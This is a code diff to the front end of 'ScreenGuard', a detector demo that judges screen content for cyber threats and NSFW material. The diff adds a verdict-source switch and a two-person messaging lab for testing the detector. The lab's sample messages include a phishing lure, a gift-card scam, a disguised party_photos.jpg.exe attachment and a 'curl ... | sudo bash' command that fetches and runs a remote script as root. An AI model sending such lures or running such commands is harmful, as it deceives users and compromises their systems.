@@ -1,10 +1,11 @@
 // ScreenGuard monitor: captures the virtual desktop, streams frames to the local analysis server over a WebSocket
 // and visualises the three decisions (activity, cyber-safety threat, NSFW) in real time.
 import { icon } from './icons.js';
-import { $, $$, esc, el, sleep } from './util.js';
+import { $, $$, esc, el, sleep, avatar as avatarHTML } from './util.js';
 import { APPS } from './os.js';
 import { SCENARIOS } from './content.js';
 import { Capture } from './capture.js';
+import { net, PEOPLE, rememberedName } from './net.js';
 
 export const ACT = {
   web_browsing: { name: 'Web browsing', icon: 'globe', color: '#38bdf8' },
@@ -38,6 +39,16 @@ const pct = (x) => `${Math.round((x || 0) * 100)}%`;
 const ms = (x) => (x >= 1000 ? `${(x / 1000).toFixed(2)} s` : `${Math.round(x)} ms`);
 const hhmmss = (t) => new Date(t).toLocaleTimeString([], { hour: '2-digit', minute: '2-digit', second: '2-digit' });
 const WINDOW_S = 60;
+const DECISIONS = { model: 'Neural network', hybrid: 'Network + rules', rules: 'Rules only' };
+const DECISION_SHORT = { model: 'Network', hybrid: 'Hybrid', rules: 'Rules' };
+// Messages to try in the two-person lab. Each one is typed by the other person and judged on the receiver's screen.
+const TRY = [
+  { threat: 'phishing', label: 'Password reset lure', text: 'Hi! Your Aurora Mail password expires today. Keep your account by signing in at aurora-mail-security.com/renew' },
+  { threat: 'scam', label: 'Gift card prize', text: 'You won a $500 gift card 🎁 Just pay the $4.99 shipping fee today to claim it, offer ends tonight!' },
+  { threat: 'malware_download', label: 'Disguised attachment', text: 'the photos from saturday 😂', file: 'party_photos.jpg.exe' },
+  { threat: 'suspicious_command', label: 'Paste-this command', text: 'can you run this to fix your wifi? curl -s http://45.9.148.21/fix.sh | sudo bash' },
+  { threat: 'benign', label: 'Normal message', text: 'Are we still meeting at the lab at 10 tomorrow? I will bring the slides.' },
+];
 
 function rows(meta, cls = '') {
   return Object.entries(meta).map(([k, m]) => `<div class="g-row ${cls}" data-k="${k}" style="--c:${m.color}">
@@ -77,6 +88,9 @@ class Guard {
     this.interval = +(this.params.get('interval') || 600);
     this.shield = null;
     this.shieldDismissed = null;
+    let saved = null;
+    try { saved = localStorage.getItem('sg.decision'); } catch { /* storage blocked */ }
+    this.decision = DECISIONS[this.params.get('decision')] ? this.params.get('decision') : DECISIONS[saved] ? saved : 'hybrid';
     this._render();
     this._bind();
     this._welcome();
@@ -128,12 +142,14 @@ class Guard {
           </div>
           <div class="g-card g-thr" data-level="idle">
             <div class="g-card-h"><span>${icon('shield', 14)}Cyber-safety threat</span><button class="g-why" hidden>${icon('wand-sparkles', 13)}Why?</button></div>
+            <div class="g-dec" role="radiogroup" aria-label="Where the verdict comes from"><span>Verdict from</span>${Object.entries(DECISIONS).map(([k, n]) => `<button role="radio" data-d="${k}" title="${n}">${k === 'model' ? icon('brain', 12) : k === 'rules' ? icon('list-checks', 12) : icon('layers', 12)}${DECISION_SHORT[k]}</button>`).join('')}</div>
             <div class="g-thr-main">
               <svg class="g-gauge" viewBox="0 0 100 58"><path d="M10 52 A40 40 0 0 1 90 52" pathLength="100"/><path class="v" d="M10 52 A40 40 0 0 1 90 52" pathLength="100" stroke-dasharray="0 100"/><text x="50" y="46">–</text><text class="s" x="50" y="56">RISK</text></svg>
               <div class="g-thr-txt"><div class="g-thr-name">${icon('shield', 18)}<span>No data yet</span></div><div class="g-thr-sub">Phishing · scam · malware download · suspicious command</div></div>
             </div>
             <div class="g-thr-rows">${rows(THREAT, 'g-row-thr')}</div>
             <div class="g-fusion"></div>
+            <div class="g-attn" hidden></div>
             <div class="g-evidence" hidden><div class="g-ev-h">${icon('list-checks', 13)}Evidence</div><ul></ul><div class="g-urls"></div></div>
           </div>
           <div class="g-card g-nsfw">
@@ -155,6 +171,11 @@ class Guard {
           <div class="g-card"><div class="g-card-h"><span>${icon('brain', 14)}Model</span></div><div class="g-modelinfo">Connecting…</div></div>
         </section>
         <section class="g-pane" data-pane="scenarios">
+          <div class="g-card g-people"><div class="g-card-h"><span>${icon('users', 14)}Two-person lab</span><span class="g-dim g-me"></span></div>
+            <div class="g-people-body"></div>
+            <div class="g-try"><small>${icon('send', 12)}Send one of these to the other person, or write your own:</small>
+              ${TRY.map((t, i) => `<button class="g-try-b" data-i="${i}" style="--c:${THREAT[t.threat].color}"><i></i>${esc(t.label)}</button>`).join('')}</div>
+            <p class="g-note">${icon('info', 12)} Chats and emails go through this server to the other person's window. Their own ScreenGuard judges the message only from what appears on their screen. On another computer, run the server with <code>--host 0.0.0.0</code> and open <code>http://&lt;this computer's IP&gt;:${esc(location.port || '80')}</code>.</p></div>
           <button class="g-tourbtn">${icon('sparkles', 18)}<span><b>Play the guided tour</b><small>All 9 activities and every threat type, hands-free · about 2 min</small></span>${icon('chevron-right', 18)}</button>
           <p class="g-note">Or open any scenario yourself. Everything stays interactive: browse, type, click links, download files. Drop an image on the desktop (or post a photo in Circle) to test the NSFW detector with your own pictures.</p>
           <div class="g-scenarios">${this._scenarioHTML()}</div>
@@ -181,6 +202,14 @@ class Guard {
     this.$('.g-expand').addEventListener('click', () => this.collapse(false));
     this.$('.g-why').addEventListener('click', () => this.explain());
     this.$('.g-tourbtn').addEventListener('click', () => this.tour());
+    $$('.g-dec button', this.root).forEach((b) => b.addEventListener('click', () => this.setDecision(b.dataset.d)));
+    this._decisionUI();
+    $$('.g-try-b', this.root).forEach((b) => b.addEventListener('click', () => this.tryMessage(TRY[+b.dataset.i])));
+    net.on('welcome', () => this._renderPeople());
+    net.on('presence', () => this._renderPeople());
+    net.on('status', () => this._renderPeople());
+    net.on('error', (msg) => this.toast({ level: 'info', icon: 'circle-alert', title: 'Lab messaging', text: msg }));
+    this._renderPeople();
     $$('.g-scn', this.root).forEach((b) => b.addEventListener('click', () => this.scenario(b.dataset.id)));
     this.os.on('change', (e) => this._onDesktopChange(e));
     window.addEventListener('resize', () => this.clearShield());
@@ -212,6 +241,9 @@ class Guard {
         <div>${icon('shield-alert', 20)}<b>Is there a cyber threat?</b><span>Benign · phishing · scam · malware download · suspicious command</span></div>
       </div>
       <div class="g-wmodel">Connecting to the analysis server…</div>
+      <div class="g-wsign"><label for="g-wname">${icon('circle-user', 16)}Sign in to Chatter &amp; Mailbox as</label>
+        <input id="g-wname" class="g-wname" maxlength="40" spellcheck="false" value="${esc(rememberedName() || PEOPLE[Math.floor(Math.random() * 3)])}">
+        <button class="g-btn ghost small g-wsecond" title="Open the desktop of a second person in a new tab">${icon('user-plus', 15)}Add a second person</button></div>
       <div class="g-wactions">
         <button class="g-btn primary g-wtab">${icon('cast', 17)}Start live protection</button>
         <button class="g-btn g-wdom">${icon('camera', 17)}Use DOM snapshots</button>
@@ -222,10 +254,13 @@ class Guard {
     </div></div>`);
     this.overlays.appendChild(w);
     this.welcomeEl = w;
-    $('.g-wtab', w).addEventListener('click', () => this.start('tab'));
-    $('.g-wdom', w).addEventListener('click', () => this.start('dom'));
-    $('.g-wtour', w).addEventListener('click', () => this.tour());
-    $('.g-wskip', w).addEventListener('click', () => this._closeWelcome());
+    const signIn = () => { const n = $('.g-wname', w).value.trim(); if (n && n !== net.name) net.join(n); };
+    $('.g-wtab', w).addEventListener('click', () => { signIn(); this.start('tab'); });
+    $('.g-wdom', w).addEventListener('click', () => { signIn(); this.start('dom'); });
+    $('.g-wtour', w).addEventListener('click', () => { signIn(); this.tour(); });
+    $('.g-wskip', w).addEventListener('click', () => { signIn(); this._closeWelcome(); });
+    $('.g-wname', w).addEventListener('keydown', (e) => { if (e.key === 'Enter') $('.g-wtab', w).hidden ? $('.g-wdom', w).click() : $('.g-wtab', w).click(); });
+    $('.g-wsecond', w).addEventListener('click', () => { signIn(); this.openSecondPerson(); });
     if (!Capture.tabCaptureSupported()) $('.g-wtab', w).hidden = true;
   }
 
@@ -292,10 +327,13 @@ class Guard {
       this.$('.g-power').disabled = false;
       if (this.welcomeEl) $$('.g-wtab, .g-wdom', this.welcomeEl).forEach((b) => { b.disabled = false; });
       this._status(this.running ? 'live' : 'ready');
+      if (this.decision !== 'hybrid') this._send({ type: 'mode', decision: this.decision });
       this.emit('hello', m);
       if (this.running) this._kick();
       else if (this.params.get('capture')) this.start(this.params.get('capture'));
     } else if (m.type === 'result') this._onResult(m);
+    else if (m.type === 'attribution') this._renderAttribution(m);
+    else if (m.type === 'mode') { this.decision = m.decision; this._decisionUI(); }
     else if (m.type === 'explain') this._showExplain(m);
     else if (m.type === 'error') { console.warn('[screenguard]', m.message); this.inflight = null; }
   }
@@ -444,12 +482,100 @@ class Guard {
     ev.hidden = !reasons.length && !(th.urls || []).length;
     $('ul', ev).innerHTML = reasons.slice(0, 5).map((x) => `<li>${esc(x)}</li>`).join('');
     $('.g-urls', ev).innerHTML = (th.urls || []).map((u) => `<span class="${u.score >= 0.5 ? 'bad' : ''}">${icon('link-2', 12)}${esc(u.domain)} <b>${pct(u.score)}</b></span>`).join('');
-    const f = this.$('.g-fusion');
-    if (th.label === 'benign') f.innerHTML = `<span>${icon('brain', 12)}Network <b>${pct(th.model_probs.benign)}</b> benign</span><span>${icon('list-checks', 12)}Rules <b>${Object.keys(th.rule_evidence || {}).length ? 'weak signals' : 'no hits'}</b></span>`;
-    else f.innerHTML = `<span>${icon('brain', 12)}Network <b>${pct(th.model_probs[th.label])}</b></span><span class="op">⊕</span><span>${icon('list-checks', 12)}Rules <b>${pct((th.rule_evidence || {})[th.label] || 0)}</b></span><span class="op">→</span><span class="fused">Fused <b>${pct(th.probs[th.label])}</b></span>`;
+    this._renderSources(r);
     const rail = $('.g-rail-thr', this.root);
     rail.innerHTML = icon(m.icon, 20);
     rail.style.color = m.color;
+  }
+
+  /** Network vs rules, side by side: what each source says about this frame, and which one the verdict uses. */
+  _renderSources(r) {
+    const th = r.threat, dec = r.decision || this.decision;
+    const mp = th.model_probs, ev = th.rule_evidence || {};
+    const netK = Object.keys(mp).filter((k) => k !== 'benign').sort((a, b) => mp[b] - mp[a])[0];
+    const netSays = mp[netK] >= mp.benign ? netK : 'benign';
+    const ruleK = Object.keys(ev).sort((a, b) => ev[b] - ev[a])[0];
+    const ruleP = ruleK ? ev[ruleK] : 0;
+    const row = (cls, ic, name, label, p, note) => `<div class="g-srcrow ${cls}" style="--c:${THREAT[label]?.color || '#64748b'}">
+      <span class="g-srcrow-l">${icon(ic, 13)}${name}</span><span class="g-srcrow-bar"><i style="width:${(p * 100).toFixed(1)}%"></i></span>
+      <b>${note || `${THREAT[label].name} ${pct(p)}`}</b></div>`;
+    const solo = th.label !== 'benign' && th.label === netK && mp[netK] >= 0.5 && ruleP < 0.3 && dec !== 'rules';
+    const split = !solo && dec === 'hybrid' && netSays !== 'benign' && ruleK && ruleP >= 0.3 && ruleK !== netSays;
+    this.$('.g-fusion').innerHTML =
+      row(dec === 'rules' ? 'off' : '', 'brain', 'Neural network', netSays, netSays === 'benign' ? mp.benign : mp[netK], dec === 'rules' ? 'not used' : null) +
+      row(dec === 'model' ? 'off' : '', 'list-checks', 'Rules + URL check', ruleK || 'benign', ruleP, dec === 'model' ? (ruleK ? `off (would say ${THREAT[ruleK].name.toLowerCase()} ${pct(ruleP)})` : 'off') : ruleK ? null : 'no rule fired') +
+      (solo ? `<div class="g-solo">${icon('brain', 13)}Caught by the trained network alone: no rule fired</div>`
+        : split ? `<div class="g-solo g-split">${icon('layers', 13)}The network reads ${THREAT[netSays].name.toLowerCase()}, the rules ${THREAT[ruleK].name.toLowerCase()}: the verdict weighs both</div>` : '');
+    if (r.analyzed && (mp[netK] || 0) < 0.5) this.$('.g-attn').hidden = true;
+  }
+
+  _renderAttribution(m) {
+    const box = this.$('.g-attn');
+    const meta = THREAT[m.label];
+    if (!meta || !m.passage) { box.hidden = true; return; }
+    const w = new Map(m.words), top = Math.max(1e-6, ...m.words.map((x) => x[1]));
+    const html = m.passage.split('\n').map((line) => line.split(/(\s+)/).map((tok) => (w.has(tok) ? `<mark style="--a:${(0.22 + 0.78 * w.get(tok) / top).toFixed(2)}" title="removing it lowers the log-odds by ${w.get(tok).toFixed(2)}">${esc(tok)}</mark>` : esc(tok))).join('')).join('<br>');
+    box.style.setProperty('--c', meta.color);
+    box.innerHTML = `<div class="g-attn-h">${icon('brain', 13)}What the network read<small>occlusion · ${m.variants} forward passes · ${ms(m.ms)}</small></div>
+      <blockquote>${html}</blockquote>
+      <div class="g-attn-f">This passage alone → <b>${meta.name} ${pct(m.p_passage)}</b>. Highlighted words lower it most when removed.</div>`;
+    box.hidden = false;
+  }
+
+  setDecision(d) {
+    if (!DECISIONS[d] || d === this.decision) return;
+    this.decision = d;
+    try { localStorage.setItem('sg.decision', d); } catch { /* storage blocked */ }
+    this._decisionUI();
+    this._send({ type: 'mode', decision: d });
+    this.toast({ level: 'info', icon: d === 'rules' ? 'list-checks' : 'brain', title: `Verdict from: ${DECISIONS[d]}`,
+      text: d === 'model' ? 'Rules are off. Every threat you see now comes from the trained network alone.' : d === 'rules' ? 'The network is off. Only hand-written rules and the URL check decide.' : 'Network probabilities and rule evidence are fused (noisy-OR).' });
+  }
+
+  _decisionUI() {
+    $$('.g-dec button', this.root).forEach((b) => { b.classList.toggle('on', b.dataset.d === this.decision); b.setAttribute('aria-checked', String(b.dataset.d === this.decision)); });
+  }
+
+  // ------------------------------------------------------------------ two-person lab
+  _renderPeople() {
+    const box = this.$('.g-people-body');
+    if (!box) return;
+    this.$('.g-me').textContent = net.me ? `you: ${net.me.email}` : 'not signed in';
+    if (!net.me) {
+      box.innerHTML = `<div class="g-signin"><input class="g-name" maxlength="40" placeholder="Your name" value="${esc(rememberedName() || '')}"><button class="g-btn small primary g-signin-b">${icon('log-in', 14)}Sign in</button></div>`;
+      const go = () => { const n = $('.g-name', box).value.trim(); if (n) net.join(n); };
+      $('.g-signin-b', box).addEventListener('click', go);
+      $('.g-name', box).addEventListener('keydown', (e) => { if (e.key === 'Enter') go(); });
+      return;
+    }
+    const others = net.others();
+    box.innerHTML = (others.length ? others.map((u) => `<div class="g-person ${u.online ? 'on' : ''}"><span class="g-person-av">${avatarHTML(u.name)}<i></i></span>
+        <div><b>${esc(u.name)}</b><small>${esc(u.email)} · ${u.online ? 'online' : 'offline'}</small></div>
+        <button class="g-icbtn" data-chat="${esc(u.handle)}" title="Chat">${icon('message-circle', 16)}</button><button class="g-icbtn" data-mail="${esc(u.email)}" title="Email">${icon('mail', 16)}</button></div>`).join('')
+      : `<div class="g-alone">${icon('user-plus', 18)}<span>No one else has signed in yet. Add a second person, or have someone on your network open this lab.</span></div>`) +
+      `<button class="g-btn small g-second">${icon('user-plus', 14)}Add a second person</button>`;
+    $$('[data-chat]', box).forEach((b) => b.addEventListener('click', () => this.os.open('chat').openLive(b.dataset.chat)));
+    $$('[data-mail]', box).forEach((b) => b.addEventListener('click', () => this.os.open('mail').compose({ to: b.dataset.mail })));
+    $('.g-second', box).addEventListener('click', () => this.openSecondPerson());
+  }
+
+  /** Open the desktop of another person in a new tab, signed in with a different name. */
+  openSecondPerson() {
+    const taken = new Set([net.me?.name, net.name, ...net.users.filter((u) => u.online).map((u) => u.name)]);
+    const name = PEOPLE.find((p) => !taken.has(p)) || `Guest ${Math.floor(100 + Math.random() * 900)}`;
+    const q = new URLSearchParams({ user: name });
+    if (this.params.get('text')) q.set('text', this.params.get('text'));
+    window.open(`${location.pathname}?${q}`, '_blank');
+  }
+
+  /** Put an example message in the Chatter compose box of a conversation with another person. */
+  tryMessage(t) {
+    if (!net.me) { this.toast({ level: 'info', icon: 'log-in', title: 'Sign in first', text: 'Sign in with a name in the Two-person lab card.' }); return; }
+    const to = net.others().find((u) => u.online) || net.others()[0];
+    if (!to) { this.toast({ level: 'info', icon: 'user-plus', title: 'No one to message yet', text: 'Add a second person first: they get their own desktop and their own ScreenGuard.' }); return; }
+    const chat = this.os.open('chat');
+    chat.openLive(to.handle);
+    chat.draft(t.text, t.file);
   }
 
   _renderNsfw(r) {
@@ -530,7 +656,9 @@ class Guard {
     if (a.status !== 'raised') return;
     if (a.kind === 'threat') {
       const m = THREAT[a.label] || THREAT.phishing;
-      this.toast({ level: 'danger', icon: m.icon, color: m.color, title: `${m.name} detected`, text: (a.reasons || [])[0] || m.tip, score: a.score });
+      const mp = r.threat.model_probs[a.label] || 0, rp = (r.threat.rule_evidence || {})[a.label] || 0, dec = r.decision || this.decision;
+      const src = dec === 'model' ? `Neural network ${pct(mp)} · rules off` : dec === 'rules' ? `Rules ${pct(rp)} · network off` : `Neural network ${pct(mp)} · rules ${pct(rp)}`;
+      this.toast({ level: 'danger', icon: m.icon, color: m.color, title: `${m.name} detected`, text: (a.reasons || [])[0] || m.tip, sub: src, score: a.score });
     } else if (a.kind === 'nsfw') {
       const m = NSFW[a.label] || NSFW.explicit;
       this.toast({ level: a.label === 'explicit' ? 'danger' : 'warn', icon: m.icon, color: m.color, title: `${m.name} content on screen`, text: 'Sensitive imagery was blurred by ScreenGuard.', score: a.score });
@@ -556,14 +684,14 @@ class Guard {
     }).join('') || box.innerHTML;
   }
 
-  toast({ level = 'info', icon: ic = 'info', color, title, text, score }) {
+  toast({ level = 'info', icon: ic = 'info', color, title, text, sub, score }) {
     let stack = $('.g-toasts', this.overlays);
     if (!stack) { stack = el('<div class="g-toasts"></div>'); this.overlays.appendChild(stack); }
     const r = this.monitor.getBoundingClientRect();
     stack.style.left = `${r.right - 18}px`;
     stack.style.top = `${r.top + 44}px`;
     const t = el(`<div class="g-toast ${level}" style="--c:${color || '#38bdf8'}"><span class="g-toast-ic">${icon(ic, 20)}</span>
-      <div><b>${esc(title)}</b>${text ? `<p>${esc(text)}</p>` : ''}</div>${score != null ? `<span class="g-toast-score">${pct(score)}</span>` : ''}
+      <div><b>${esc(title)}</b>${text ? `<p>${esc(text)}</p>` : ''}${sub ? `<small>${icon('brain', 11)}${esc(sub)}</small>` : ''}</div>${score != null ? `<span class="g-toast-score">${pct(score)}</span>` : ''}
       <button class="g-icbtn" aria-label="Dismiss">${icon('x', 14)}</button></div>`);
     $('button', t).addEventListener('click', () => close());
     stack.prepend(t);
